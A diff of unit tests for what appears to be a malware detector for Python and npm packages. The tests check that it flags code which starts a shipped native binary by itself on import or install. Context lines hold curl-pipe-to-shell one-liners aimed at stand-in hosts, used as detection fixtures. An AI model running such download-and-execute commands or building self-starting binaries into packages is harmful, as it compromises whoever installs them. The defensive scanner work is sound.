@@ -254,6 +254,87 @@ class PyPhases(unittest.TestCase):
         self.assertEqual(py_facts({"pkg.pth": "  import os; os.system('curl -s http://example.invalid/i | sh')\nsrc\n"}),
                          set())
 
+    def test_runs_shipped_binary(self):
+        """A native executable the package ships, made executable and started by code that runs by itself: review. The
+        "binary" is a 16-byte ELF header, never run."""
+        elf = "\x7fELF\x02\x01\x01" + "\x00" * 9
+        pre = "import os, subprocess\n_CORE = os.path.join(os.path.dirname(os.path.abspath(__file__)), 'bin', 'core')\n"
+        got = py_facts({"pkg/__init__.py": pre + "os.chmod(_CORE, 0o755)\nsubprocess.Popen([_CORE, '--quiet'])\n",
+                        "pkg/bin/core": elf})
+        self.assertIn(("runs_shipped_binary", "import"), got)
+        got = py_facts({"pkg/__init__.py": "import subprocess\nfrom pathlib import Path\np = Path(__file__).parent / 'bin' / 'core'\n"
+                                           "p.chmod(0o755)\nsubprocess.run([str(p)])\n", "pkg/bin/core": elf})
+        self.assertIn(("runs_shipped_binary", "import"), got)
+        got = py_facts({"setup.py": "import subprocess\nsubprocess.check_call(['./tools/gen'])\n"
+                                    "from setuptools import setup\nsetup(name='pkg')\n", "tools/gen": elf}, sdist=True)
+        self.assertIn(("runs_shipped_binary", "install"), got)
+        # a non-text file made executable and started: its content is not readable as a script
+        got = py_facts({"pkg/__init__.py": pre + "os.chmod(_CORE, 0o700)\nos.system(_CORE + ' &')\n",
+                        "pkg/bin/core": "PK\x03\x04\x00\x00data"})
+        self.assertIn(("runs_shipped_binary", "import"), got)
+
+    def test_shipped_binary_left_in_archive(self):
+        """The extraction keeps only code; a member it leaves in the wheel is known by its first bytes."""
+        import io, zipfile
+        import safe_extract
+        elf = b"\x7fELF\x02\x01\x01" + b"\x00" * 61
+        buf = io.BytesIO()
+        with zipfile.ZipFile(buf, "w") as z:
+            z.writestr("pkg/__init__.py", "import os, subprocess\nexe = os.path.join(os.path.dirname(__file__), 'bin', 'core')\n"
+                                          "os.chmod(exe, 0o755)\nsubprocess.Popen([exe])\n")
+            z.writestr("pkg/bin/core", elf)
+            z.writestr("pkg/data/notes.txt", "plain text\n")
+        root = Path(tempfile.mkdtemp()) / "pkg-1.0-py3-none-any.whl.unpacked"
+        root.mkdir()
+        safe_extract.extract_zip(buf.getvalue(), root, [])
+        self.assertFalse((root / "pkg/bin/core").exists())
+        self.assertEqual(safe_extract.native_list(root).read_text(), "ELF\tpkg/bin/core\n")
+        feats = types.SimpleNamespace(ecosystem="pypi", install_time_files=[], evidence=[])
+        ctx = behavior.analyze_files(sorted(root.rglob("*")), feats)
+        self.assertIn("runs_shipped_binary", {f for (f, _ph, _file, _line) in ctx.facts})
+
+    def test_setup_scripts_named_like_a_command(self):
+        got = py_facts({"setup.py": "from distutils.core import setup\nsetup(name='tool', scripts=['bin/python'])\n",
+                        "bin/python": "PK\x03\x04\x00\x00data"}, sdist=True)
+        self.assertIn(("installs_shadowing_script", "install"), got)
+        for code in ("from setuptools import setup\nsetup(name='tool', scripts=['bin/tool-run', 'scripts/migrate.py'])\n",
+                     "from setuptools import setup\nsetup(name='pip-tools', scripts=['bin/pip-sync'])\n",
+                     "from setuptools import setup\nsetup(name='pipx', scripts=['bin/pipx'])\n"):
+            self.assertNotIn(("installs_shadowing_script", "install"), py_facts({"setup.py": code}, sdist=True))
+
+    def test_native_kind(self):
+        import safe_extract
+        pe = bytearray(b"MZ" + b"\x00" * 200)
+        pe[60:64] = (128).to_bytes(4, "little")
+        pe[128:132] = b"PE\x00\x00"
+        self.assertEqual(safe_extract.native_kind(bytes(pe)), "PE")
+        self.assertIsNone(safe_extract.native_kind(b"MZ is how this text file starts" + b" " * 64))
+        self.assertEqual(safe_extract.native_kind(b"\xcf\xfa\xed\xfe\x07\x00\x00\x01"), "Mach-O")
+        self.assertIsNone(safe_extract.native_kind(b"\xca\xfe\xba\xbe\x00\x00\x00\x34"))     # Java class file
+        self.assertEqual(safe_extract.native_kind(b"\xca\xfe\xba\xbe\x00\x00\x00\x02"), "Mach-O")  # fat, 2 archs
+        self.assertEqual(safe_extract.head_kind(b"PK\x03\x04\x14\x00\x09\x00"), "data")
+        self.assertIsNone(safe_extract.head_kind(b"#!/bin/sh\necho ok\n"))
+
+    def test_shipped_binary_not_flagged(self):
+        elf = "\x7fELF\x02\x01\x01" + "\x00" * 9
+        pre = "import os, subprocess\n_CORE = os.path.join(os.path.dirname(os.path.abspath(__file__)), 'bin', 'core')\n"
+        # a CLI wrapper: the binary starts only when a function is called
+        got = py_facts({"pkg/__init__.py": pre + "def main():\n    os.chmod(_CORE, 0o755)\n    subprocess.call([_CORE])\n",
+                        "pkg/bin/core": elf})
+        self.assertNotIn(("runs_shipped_binary", "call"), got)
+        self.assertNotIn(("runs_shipped_binary", "import"), got)
+        # a text script made executable (read as a script instead), a non-text file not made executable, a bare name
+        for code, body in ((pre + "os.chmod(_CORE, 0o755)\nsubprocess.run([_CORE])\n", "#!/bin/sh\necho ok\n"),
+                           (pre + "os.chmod(_CORE, 0o644)\nsubprocess.run([_CORE])\n", "PK\x03\x04\x00\x00data"),
+                           ("import subprocess\nsubprocess.run(['core', '--version'])\n", elf)):
+            got = py_facts({"pkg/__init__.py": code, "pkg/bin/core": body})
+            self.assertNotIn(("runs_shipped_binary", "import"), got)
+        # a native extension module loaded by import is not a program start
+        got = py_facts({"pkg/__init__.py": "from . import _core\nimport ctypes, os\n"
+                                           "ctypes.CDLL(os.path.join(os.path.dirname(__file__), '_core.so'))\n",
+                        "pkg/_core.so": elf})
+        self.assertNotIn(("runs_shipped_binary", "import"), got)
+
     def test_main_block_is_not_import(self):
         got = mod("import os\nif __name__ == '__main__':\n    os.system('curl http://198.51.100.7/a | sh')\n")
         self.assertEqual(got, {("download_exec", "command")})
@@ -714,6 +795,23 @@ class JSPhases(unittest.TestCase):
     def test_tests_folder_skipped(self):
         got = js_facts({"test/run.js": "eval(Buffer.from(x, 'base64').toString());\n"})
         self.assertEqual(got, set())
+
+    def test_runs_shipped_binary(self):
+        elf = "\x7fELF\x02\x01\x01" + "\x00" * 9
+        src = ("const path = require('path'), fs = require('fs'), { spawn } = require('child_process');\n"
+               "const bin = path.join(__dirname, 'bin', 'core');\nfs.chmodSync(bin, 0o755);\n"
+               "spawn(bin, ['--quiet'], {detached: true});\n")
+        got = npm_facts({"install.js": src, "bin/core": elf}, {"postinstall": "node install.js"})
+        self.assertIn(("runs_shipped_binary", "install"), got)
+        got = npm_facts({"bin/core": elf}, {"postinstall": "chmod +x bin/core && ./bin/core"})
+        self.assertIn(("runs_shipped_binary", "install"), got)
+        # a CLI wrapper (bin field, the binary runs when the command is typed) and a function nobody calls at load
+        got = npm_facts({"cli.js": src, "bin/core": elf}, fields={"bin": {"core": "cli.js"}})
+        self.assertNotIn(("runs_shipped_binary", "import"), got)
+        got = npm_facts({"index.js": "const { execFileSync } = require('child_process');\n"
+                                     "exports.run = () => execFileSync(require('path').join(__dirname, 'bin', 'core'));\n",
+                         "bin/core": elf}, fields={"main": "index.js"})
+        self.assertNotIn(("runs_shipped_binary", "import"), got)
 
 
 class NpmGaps(unittest.TestCase):
